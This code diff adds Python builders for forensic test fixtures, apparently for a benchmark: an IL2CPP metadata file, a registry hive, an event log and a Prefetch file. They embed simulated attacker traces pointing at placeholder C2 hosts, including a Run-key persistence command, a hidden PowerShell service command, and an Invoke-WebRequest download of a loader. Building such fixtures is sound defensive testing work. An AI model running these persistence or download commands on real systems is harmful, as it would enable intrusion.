@@ -1280,3 +1280,374 @@ def build_pe_obfuscated_strings_fixture() -> bytes:
     return bytes(buf)
 
 
+def build_il2cpp_global_metadata_fixture() -> bytes:
+    """Build a valid Unity IL2CPP v29 `global-metadata.dat` fixture with assemblies, types, methods & C2 literals."""
+    # 1. Build `#string` NUL-terminated UTF-8 string pool
+    str_pool = bytearray(b"\x00")
+    str_idx: dict[str, int] = {"": 0}
+
+    def _add_str(text: str) -> int:
+        if text in str_idx:
+            return str_idx[text]
+        off = len(str_pool)
+        str_pool.extend(text.encode("utf-8") + b"\x00")
+        str_idx[text] = off
+        return off
+
+    s_asm_user = _add_str("Assembly-CSharp.dll")
+    s_asm_unity = _add_str("UnityEngine.CoreModule.dll")
+    s_mod = _add_str("<Module>")
+    s_ns_net = _add_str("Game.Net")
+    s_cls_auth = _add_str("AuthClient")
+    s_ns_sec = _add_str("Game.Security")
+    s_cls_cry = _add_str("CryptoManager")
+    s_m_dec = _add_str("DecryptConfig")
+    s_m_ver = _add_str("VerifyLicense")
+    s_m_upd = _add_str("Update")
+    while len(str_pool) % 4 != 0:
+        str_pool.append(0)
+
+    # 2. Build Il2CppStringLiteral + stringLiteralData
+    literals = (
+        "https://game-c2.example.invalid/api/v3/handshake",
+        "AES_KEY=BENCH-IL2CPP-SECRET-2027",
+        "UnityPlayer",
+    )
+    lit_table = bytearray()
+    lit_data = bytearray()
+    for lit in literals:
+        raw = lit.encode("utf-8")
+        lit_table.extend(struct.pack("<II", len(raw), len(lit_data)))
+        lit_data.extend(raw)
+    while len(lit_data) % 4 != 0:
+        lit_data.append(0)
+
+    # 3. Build Il2CppTypeDefinition (stride 88, v29)
+    type_stride = 88
+    type_defs = bytearray()
+    for name_i, ns_i in ((s_mod, 0), (s_cls_auth, s_ns_net), (s_cls_cry, s_ns_sec)):
+        row = bytearray(type_stride)
+        struct.pack_into("<ii", row, 0, name_i, ns_i)
+        type_defs.extend(row)
+
+    # 4. Build Il2CppMethodDefinition (stride 32, v29)
+    method_stride = 32
+    method_defs = bytearray()
+    for name_i, decl_type in ((s_m_dec, 1), (s_m_ver, 2), (s_m_upd, 1)):
+        row = bytearray(method_stride)
+        struct.pack_into("<ii", row, 0, name_i, decl_type)
+        method_defs.extend(row)
+
+    # 5. Build Il2CppImageDefinition (stride 40, v29)
+    image_stride = 40
+    image_defs = bytearray()
+    for name_i, t_start, t_cnt in ((s_asm_user, 1, 2), (s_asm_unity, 0, 1)):
+        row = bytearray(image_stride)
+        struct.pack_into("<iiii", row, 0, name_i, 0, t_start, t_cnt)
+        image_defs.extend(row)
+
+    # 6. Assemble 256-byte Il2CppGlobalMetadataHeader + tables
+    hdr_size = 0x100
+    lit_off = hdr_size
+    lit_data_off = lit_off + len(lit_table)
+    str_off = lit_data_off + len(lit_data)
+    meth_off = str_off + len(str_pool)
+    type_off = meth_off + len(method_defs)
+    img_off = type_off + len(type_defs)
+
+    hdr = bytearray(hdr_size)
+    struct.pack_into("<II", hdr, 0x00, 0xFAB11BAF, 29)
+    struct.pack_into("<II", hdr, 0x08, lit_off, len(lit_table))
+    struct.pack_into("<II", hdr, 0x10, lit_data_off, len(lit_data))
+    struct.pack_into("<II", hdr, 0x18, str_off, len(str_pool))
+    struct.pack_into("<II", hdr, 0x30, meth_off, len(method_defs))
+    struct.pack_into("<II", hdr, 0xA0, type_off, len(type_defs))
+    struct.pack_into("<II", hdr, 0xA8, img_off, len(image_defs))
+
+    return bytes(hdr + lit_table + lit_data + str_pool + method_defs + type_defs + image_defs)
+
+
+def _compress_xpress_huff_portable(raw: bytes) -> bytes:
+    """Deterministic cross-platform pure-Python `[MS-XCA]` XPRESS Huffman encoder (valid for Windows ntdll & pure-Python decoder)."""
+    # Canonical code lengths: symbols 0..254 => 8 bits (codes 0x00..0xFE), sym 255 => 9 bits (0x1FE), sym 256 (EOB) => 9 bits (0x1FF)
+    tbl = bytearray(256)
+    for sym in range(255):
+        if sym % 2 == 0:
+            tbl[sym // 2] |= 8
+        else:
+            tbl[sym // 2] |= 8 << 4
+    tbl[255 // 2] |= 9 << 4  # symbol 255 = 9 bits
+    tbl[256 // 2] |= 9       # symbol 256 (EOB) = 9 bits
+
+    out = bytearray()
+    for start in range(0, len(raw), 65536):
+        chunk = raw[start : start + 65536]
+        out.extend(tbl)
+        # Emit MSB-first bits packed into 16-bit LE words
+        words: list[int] = []
+        cur = 0
+        nbits = 0
+
+        for b in chunk:
+            code, width = (b, 8) if b < 255 else (0x1FE, 9)
+            cur = (cur << width) | code
+            nbits += width
+            while nbits >= 16:
+                shift = nbits - 16
+                words.append((cur >> shift) & 0xFFFF)
+                cur &= (1 << shift) - 1
+                nbits -= 16
+        if start + len(chunk) >= len(raw):
+            cur = (cur << 9) | 0x1FF  # EOB symbol 256
+            nbits += 9
+            while nbits >= 16:
+                shift = nbits - 16
+                words.append((cur >> shift) & 0xFFFF)
+                cur &= (1 << shift) - 1
+                nbits -= 16
+        if nbits > 0:
+            words.append((cur << (16 - nbits)) & 0xFFFF)
+        # Ensure at least 2 words for MS-XCA initial 32-bit bit-buffer prefetch
+        while len(words) < 2:
+            words.append(0)
+        for w in words:
+            out.extend(struct.pack("<H", w))
+    return bytes(out)
+
+
+def build_win_dfir_regf_fixture() -> bytes:
+    """Build a valid Windows Registry hive (`regf`) with Run persistence and ROT13 UserAssist execution entry."""
+    import codecs
+
+    ft_2027 = 134170000000000000  # ~2027-03 UTC FILETIME
+    hbin = bytearray(0x2000)
+    hbin[0:4] = b"hbin"
+    struct.pack_into("<II", hbin, 4, 0, len(hbin))
+    cursor = 0x20
+
+    def _alloc_cell(payload: bytes) -> int:
+        nonlocal cursor
+        total = ((4 + len(payload) + 7) // 8) * 8
+        rel = cursor
+        struct.pack_into("<i", hbin, rel, -total)
+        hbin[rel + 4 : rel + 4 + len(payload)] = payload
+        cursor += total
+        return rel
+
+    def _make_vk(name: str, dtype: int, val_bytes: bytes) -> int:
+        data_off = _alloc_cell(val_bytes)
+        name_b = name.encode("latin-1")
+        vk = bytearray(20 + len(name_b))
+        vk[0:2] = b"vk"
+        struct.pack_into("<HIIIH", vk, 2, len(name_b), len(val_bytes), data_off, dtype, 0x0001)
+        vk[20:] = name_b
+        return _alloc_cell(bytes(vk))
+
+    def _make_nk(name: str, *, subkeys: list[int] | None = None, values: list[int] | None = None) -> int:
+        sub_off = 0xFFFFFFFF
+        sub_cnt = len(subkeys or [])
+        if subkeys:
+            lh = bytearray(4 + len(subkeys) * 8)
+            lh[0:2] = b"lh"
+            struct.pack_into("<H", lh, 2, len(subkeys))
+            for i, sk in enumerate(subkeys):
+                struct.pack_into("<II", lh, 4 + i * 8, sk, 0)
+            sub_off = _alloc_cell(bytes(lh))
+        val_off = 0xFFFFFFFF
+        val_cnt = len(values or [])
+        if values:
+            vl = bytearray()
+            for v in values:
+                vl.extend(struct.pack("<I", v))
+            val_off = _alloc_cell(bytes(vl))
+        name_b = name.encode("latin-1")
+        nk = bytearray(0x4C + len(name_b))
+        nk[0:2] = b"nk"
+        struct.pack_into("<HQ", nk, 2, 0x0020, ft_2027)
+        struct.pack_into("<I", nk, 0x14, sub_cnt)
+        struct.pack_into("<I", nk, 0x1C, sub_off)
+        struct.pack_into("<I", nk, 0x24, val_cnt)
+        struct.pack_into("<I", nk, 0x28, val_off)
+        struct.pack_into("<H", nk, 0x48, len(name_b))
+        nk[0x4C:] = name_b
+        return _alloc_cell(bytes(nk))
+
+    # Build Run persistence value
+    run_cmd = "C:\\ProgramData\\BenchTemp\\stage_loader.exe --sync https://dfir-c2.example.invalid/reg\x00"
+    vk_run = _make_vk("BenchUpdater", 1, run_cmd.encode("utf-16-le"))
+    nk_run = _make_nk("Run", values=[vk_run])
+
+    # Build UserAssist ROT13 execution artifact (72-byte Win7+ blob: run_count=5 @ +4, last_exec @ +60)
+    ua_target = "C:\\ProgramData\\BenchTemp\\stage_loader.exe"
+    ua_rot13 = codecs.encode(ua_target, "rot_13")
+    ua_blob = bytearray(72)
+    struct.pack_into("<I", ua_blob, 4, 5)
+    struct.pack_into("<Q", ua_blob, 60, ft_2027)
+    vk_ua = _make_vk(ua_rot13, 3, bytes(ua_blob))
+    nk_count = _make_nk("Count", values=[vk_ua])
+    nk_guid = _make_nk("{CEBFF5CD-ACE2-4F4F-9178-9926F41749EA}", subkeys=[nk_count])
+    nk_ua = _make_nk("UserAssist", subkeys=[nk_guid])
+    nk_expl = _make_nk("Explorer", subkeys=[nk_ua])
+
+    nk_cv = _make_nk("CurrentVersion", subkeys=[nk_run, nk_expl])
+    nk_win = _make_nk("Windows", subkeys=[nk_cv])
+    nk_ms = _make_nk("Microsoft", subkeys=[nk_win])
+    nk_sw = _make_nk("Software", subkeys=[nk_ms])
+    root_off = _make_nk("CMI-CreateHive", subkeys=[nk_sw])
+
+    # 4096-byte regf base block
+    base = bytearray(0x1000)
+    base[0:4] = b"regf"
+    struct.pack_into("<IIQII", base, 4, 7, 7, ft_2027, 1, 5)
+    struct.pack_into("<II", base, 36, root_off, len(hbin))
+    hive_name_u16 = "NTUSER.DAT\x00".encode("utf-16-le")
+    base[48 : 48 + len(hive_name_u16)] = hive_name_u16
+    return bytes(base + hbin)
+
+
+def build_win_dfir_evtx_fixture() -> bytes:
+    """Build a valid Windows Event Log (`.evtx`) fixture with BinXML EventID 7045 and 4104 records."""
+    ft_2027 = 134170000000000000
+    chunk = bytearray(65536)
+    chunk[0:8] = b"ElfChnk\x00"
+    struct.pack_into("<QQQQ", chunk, 8, 1, 2, 1, 2)
+
+    def _binxml_elem(
+        base_chunk_off: int,
+        tag: str,
+        value: str = "",
+        *,
+        attr_name: str = "",
+        attr_val: str = "",
+        children: bytes = b"",
+    ) -> bytes:
+        b = bytearray()
+        has_attr = bool(attr_name)
+        b.append(0x41 if has_attr else 0x01)
+        # dependency_id(2) + data_size(4) + name_off(4)
+        name_off = base_chunk_off + len(b) + 10
+        b.extend(struct.pack("<HII", 0xFFFF, 0, name_off))
+        # Inline BinXMLName: next(4) + hash(2) + char_cnt(2) + utf16le + NUL(2)
+        tag_u16 = tag.encode("utf-16-le")
+        b.extend(struct.pack("<IHH", 0, 0, len(tag)))
+        b.extend(tag_u16 + b"\x00\x00")
+        if has_attr:
+            attr_buf = bytearray()
+            attr_base = base_chunk_off + len(b) + 4
+            attr_buf.append(0x06)
+            aname_off = attr_base + len(attr_buf) + 4
+            attr_buf.extend(struct.pack("<I", aname_off))
+            an_u16 = attr_name.encode("utf-16-le")
+            attr_buf.extend(struct.pack("<IHH", 0, 0, len(attr_name)))
+            attr_buf.extend(an_u16 + b"\x00\x00")
+            av_u16 = attr_val.encode("utf-16-le")
+            attr_buf.extend(struct.pack("<BBH", 0x05, 0x01, len(attr_val)))
+            attr_buf.extend(av_u16)
+            b.extend(struct.pack("<I", len(attr_buf)))
+            b.extend(attr_buf)
+        if not value and not children:
+            b.append(0x03)  # CloseEmptyElement
+            return bytes(b)
+        b.append(0x02)  # CloseStartElement
+        if value:
+            v_u16 = value.encode("utf-16-le")
+            b.extend(struct.pack("<BBH", 0x05, 0x01, len(value)))
+            b.extend(v_u16)
+        if children:
+            b.extend(children)
+        b.append(0x04)  # EndElement
+        return bytes(b)
+
+    def _write_record(rec_off: int, rec_id: int, event_id: str, provider: str, channel: str, data_pairs: list[tuple[str, str]]) -> int:
+        bx_start = rec_off + 24
+        bx = bytearray(b"\x0f\x01\x01\x00")  # FragmentHeader
+
+        # Build inner System + EventData sequentially computing exact chunk offsets
+        # Event open:
+        ev_hdr = bytearray()
+        ev_hdr.append(0x01)
+        ev_name_off = bx_start + len(bx) + 1 + 10
+        ev_hdr.extend(struct.pack("<HII", 0xFFFF, 0, ev_name_off))
+        ev_hdr.extend(struct.pack("<IHH", 0, 0, 5) + "Event".encode("utf-16-le") + b"\x00\x00")
+        ev_hdr.append(0x02)
+        bx.extend(ev_hdr)
+
+        bx.extend(_binxml_elem(bx_start + len(bx), "Provider", attr_name="Name", attr_val=provider))
+        bx.extend(_binxml_elem(bx_start + len(bx), "EventID", event_id))
+        bx.extend(_binxml_elem(bx_start + len(bx), "Channel", channel))
+        bx.extend(_binxml_elem(bx_start + len(bx), "Computer", "BENCH-WIN11"))
+        for k, v in data_pairs:
+            bx.extend(_binxml_elem(bx_start + len(bx), "Data", v, attr_name="Name", attr_val=k))
+
+        bx.append(0x04)  # </Event>
+        bx.append(0x00)  # EOF
+
+        # Pad record size to multiple of 4
+        while (24 + len(bx) + 4) % 4 != 0:
+            bx.append(0x00)
+        rec_size = 24 + len(bx) + 4
+        struct.pack_into("<4sIQQ", chunk, rec_off, b"\x2a\x2a\x00\x00", rec_size, rec_id, ft_2027)
+        chunk[bx_start : bx_start + len(bx)] = bx
+        struct.pack_into("<I", chunk, rec_off + rec_size - 4, rec_size)
+        return rec_off + rec_size
+
+    pos = 512
+    pos = _write_record(
+        pos,
+        1,
+        "7045",
+        "Service Control Manager",
+        "System",
+        [
+            ("ServiceName", "BenchPersistSvc"),
+            ("ImagePath", "powershell.exe -NoP -W Hidden -c https://dfir-c2.example.invalid/svc"),
+        ],
+    )
+    pos = _write_record(
+        pos,
+        2,
+        "4104",
+        "Microsoft-Windows-PowerShell",
+        "Microsoft-Windows-PowerShell/Operational",
+        [
+            ("ScriptBlockText", "Invoke-WebRequest https://dfir-c2.example.invalid/ps1 -OutFile C:\\ProgramData\\BenchTemp\\stage_loader.exe"),
+        ],
+    )
+    struct.pack_into("<I", chunk, 48, pos)  # free_space_offset
+
+    # 4096-byte ElfFile header
+    hdr = bytearray(4096)
+    hdr[0:8] = b"ElfFile\x00"
+    struct.pack_into("<QQQIH H H H", hdr, 8, 0, 0, 3, 128, 1, 3, 4096, 1)
+    return bytes(hdr + chunk)
+
+
+def build_win_dfir_prefetch_fixture() -> bytes:
+    """Build a valid Windows 10/11 `MAM\\x04` XPRESS-Huffman-compressed Prefetch (v30) fixture."""
+    ft_2027 = 134170000000000000
+    filenames = (
+        "\\VOLUME{01d9-bench}\\WINDOWS\\SYSTEM32\\NTDLL.DLL",
+        "\\VOLUME{01d9-bench}\\WINDOWS\\SYSTEM32\\KERNEL32.DLL",
+        "\\VOLUME{01d9-bench}\\USERS\\PUBLIC\\TEMP\\STAGE_LOADER.EXE",
+        "\\VOLUME{01d9-bench}\\PROGRAMDATA\\BENCH\\DROP.DLL",
+    )
+    fn_blob = ("\x00".join(filenames) + "\x00").encode("utf-16-le")
+    fn_off = 0x130
+    total_uncomp = fn_off + len(fn_blob)
+
+    scca = bytearray(total_uncomp)
+    struct.pack_into("<I4sII", scca, 0, 30, b"SCCA", 0x11, total_uncomp)
+    exe_u16 = "STAGE_LOADER.EXE\x00".encode("utf-16-le")
+    scca[16 : 16 + len(exe_u16)] = exe_u16
+    struct.pack_into("<I", scca, 76, 0x1A2B3C4D)
+    struct.pack_into("<I", scca, 0x54, 0x128)  # Win10 1903+ metrics_off => run_count at 0xC8
+    struct.pack_into("<III", scca, 0x64, fn_off, len(fn_blob), 1)
+    struct.pack_into("<Q", scca, 0x80, ft_2027)
+    struct.pack_into("<I", scca, 0xC8, 5)
+    scca[fn_off : fn_off + len(fn_blob)] = fn_blob
+
+    compressed = _compress_xpress_huff_portable(bytes(scca))
+    return b"MAM\x04" + struct.pack("<I", len(scca)) + compressed
+
+
+
